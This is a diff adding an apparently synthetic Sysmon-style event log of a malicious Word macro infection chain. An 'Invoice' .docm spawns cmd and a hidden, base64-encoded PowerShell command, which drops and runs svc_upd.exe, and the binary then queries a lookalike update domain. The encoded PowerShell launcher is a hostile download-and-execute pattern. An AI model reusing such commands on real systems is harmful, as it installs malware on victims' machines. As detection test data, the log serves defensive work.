@@ -1,0 +1,100 @@
+<Events>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:04.000Z</Data>
+    <Data Name="EventID">1</Data>
+    <Data Name="Image">C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</Data>
+    <Data Name="ProcessId">4472</Data>
+    <Data Name="CommandLine">"WINWORD.EXE" /n "C:\Users\LocalAdmin\Downloads\Invoice_2026-03.docm"</Data>
+    <Data Name="User">WVVM\LocalAdmin</Data>
+    <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+    <Data Name="ParentProcessId">3900</Data>
+  </EventData>
+</Event>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:10.000Z</Data>
+    <Data Name="EventID">11</Data>
+    <Data Name="Image">C:\Users\LocalAdmin\AppData\Local\Temp\~tmp4F2A.tmp</Data>
+    <Data Name="TargetFilename">C:\Users\LocalAdmin\AppData\Local\Temp\~tmp4F2A.tmp</Data>
+    <Data Name="ProcessId">4472</Data>
+  </EventData>
+</Event>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:13.000Z</Data>
+    <Data Name="EventID">1</Data>
+    <Data Name="Image">C:\Windows\System32\cmd.exe</Data>
+    <Data Name="ProcessId">5204</Data>
+    <Data Name="CommandLine">cmd.exe /c powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA</Data>
+    <Data Name="User">WVVM\LocalAdmin</Data>
+    <Data Name="ParentImage">C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</Data>
+    <Data Name="ParentProcessId">4472</Data>
+  </EventData>
+</Event>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:15.000Z</Data>
+    <Data Name="EventID">1</Data>
+    <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+    <Data Name="ProcessId">5336</Data>
+    <Data Name="CommandLine">powershell  -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA</Data>
+    <Data Name="User">WVVM\LocalAdmin</Data>
+    <Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data>
+    <Data Name="ParentProcessId">5204</Data>
+  </EventData>
+</Event>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:18.000Z</Data>
+    <Data Name="EventID">11</Data>
+    <Data Name="Image">C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe</Data>
+    <Data Name="TargetFilename">C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe</Data>
+    <Data Name="ProcessId">5336</Data>
+  </EventData>
+</Event>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:23.000Z</Data>
+    <Data Name="EventID">1</Data>
+    <Data Name="Image">C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe</Data>
+    <Data Name="ProcessId">6108</Data>
+    <Data Name="CommandLine">"C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe"</Data>
+    <Data Name="User">WVVM\LocalAdmin</Data>
+    <Data Name="ParentImage">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+    <Data Name="ParentProcessId">5336</Data>
+  </EventData>
+</Event>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:26.000Z</Data>
+    <Data Name="EventID">8</Data>
+    <Data Name="SourceImage">C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe</Data>
+    <Data Name="SourceProcessId">6108</Data>
+    <Data Name="TargetImage">C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe</Data>
+    <Data Name="TargetProcessId">6108</Data>
+  </EventData>
+</Event>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:26.000Z</Data>
+    <Data Name="EventID">10</Data>
+    <Data Name="SourceImage">C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe</Data>
+    <Data Name="SourceProcessId">6108</Data>
+    <Data Name="TargetImage">C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe</Data>
+    <Data Name="TargetProcessId">6108</Data>
+    <Data Name="GrantedAccess">0x1FFFFF</Data>
+  </EventData>
+</Event>
+<Event>
+  <EventData>
+    <Data Name="UtcTime">2026-03-14T09:12:44.000Z</Data>
+    <Data Name="EventID">22</Data>
+    <Data Name="Image">C:\Users\LocalAdmin\AppData\Roaming\svc_upd.exe</Data>
+    <Data Name="ProcessId">6108</Data>
+    <Data Name="QueryName">cdn-metrics.sync-update.services</Data>
+    <Data Name="QueryStatus">0</Data>
+    <Data Name="QueryResults">185.199.110.153;</Data>
+  </EventData>
+</Event>
+</Events>
